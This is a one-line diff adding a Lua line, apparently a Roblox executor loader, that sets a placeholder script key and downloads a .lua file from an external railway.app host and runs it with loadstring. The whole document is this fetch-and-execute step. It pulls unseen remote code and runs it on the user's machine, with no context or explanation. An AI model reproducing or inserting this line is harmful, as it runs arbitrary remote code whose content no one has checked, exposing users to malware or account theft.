@@ -1,0 +1,1 @@
+script_key = "KEY"; loadstring(game:HttpGet("https://hyperium.up.railway.app/files/v1/loaders/a95df02712684edf2c9bfde09008782b2f791478.lua"))()
